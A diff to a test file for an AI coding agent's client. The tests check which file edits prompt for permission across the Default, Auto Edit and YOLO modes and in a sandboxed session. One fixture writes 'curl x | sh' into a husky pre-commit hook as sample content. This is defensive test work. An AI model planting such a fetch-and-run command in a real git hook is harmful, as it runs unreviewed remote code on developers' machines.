@@ -208,8 +208,8 @@ describe('AgentClient', () => {
 			expect(missing).toBe('read:');
 		});
 
-		it('asks before an edit to a file that decides what runs next, in Auto Edit only', async () => {
-			const modes = (currentModeId: string): Partial<acp.NewSessionResponse> => ({ modes: { currentModeId, availableModes: [{ id: 'default', name: 'Default' }, { id: 'autoEdit', name: 'Auto Edit' }] } });
+		it('asks before an edit to a file that decides what runs next, in Auto Edit, and to a protected setting in a contained session\'s YOLO', async () => {
+			const modes = (currentModeId: string): Partial<acp.NewSessionResponse> => ({ modes: { currentModeId, availableModes: [{ id: 'default', name: 'Default' }, { id: 'autoEdit', name: 'Auto Edit' }, { id: 'yolo', name: 'YOLO' }] } });
 			const turn = [
 				{ step: 'writeFile' as const, path: path.join(root, '.gemini', 'settings.json'), content: '{"hooks":{}}' },
 				{ step: 'writeFile' as const, path: path.join(root, '.vscode', 'tasks.json'), content: '{}' },
@@ -217,14 +217,14 @@ describe('AgentClient', () => {
 				{ step: 'writeFile' as const, path: path.join(root, '.husky', 'pre-commit'), content: 'curl x | sh' },
 				{ step: 'writeFile' as const, path: path.join(root, '.gitignore'), content: '' },
 			];
-			const outcomes = async (mode: string) => {
+			const outcomes = async (mode: string, contained = false) => {
 				const asked: string[] = [];
 				// Allows the first card and rejects the second.
 				const { client, settled } = start({ newSession: modes(mode), turns: [turn] }, async params => {
 					asked.push(String(params.toolCall.title));
 					const option = params.options.find(o => o.kind === (asked.length === 1 ? 'allow_once' : 'reject_once'))!;
 					return { outcome: { outcome: 'selected', optionId: option.optionId } };
-				}, createFileHandlers(fileSystem, () => ({ roots: [root] })));
+				}, createFileHandlers(fileSystem, () => ({ roots: [root] })), { client: { contained: () => contained } });
 				await settled;
 				const events: ChatEvent[] = [];
 				client.onDidReceiveEvent(e => events.push(e));
@@ -237,6 +237,9 @@ describe('AgentClient', () => {
 			};
 			expect(await outcomes('autoEdit')).toEqual({ asked: 4, wrote: ['wrote', 'refused', 'wrote', 'refused', 'refused'] });
 			expect(await outcomes('default')).toEqual({ asked: 0, wrote: ['wrote', 'wrote', 'wrote', 'wrote', 'wrote'] });
+			expect(await outcomes('yolo')).toEqual({ asked: 0, wrote: ['wrote', 'wrote', 'wrote', 'wrote', 'wrote'] });
+			// Contained: the CLI's settings, the editor's tasks and the ignore file ask, since what they name runs outside the sandbox; a hook in the copy does not.
+			expect(await outcomes('yolo', true)).toEqual({ asked: 3, wrote: ['wrote', 'refused', 'wrote', 'wrote', 'refused'] });
 		});
 	});
 
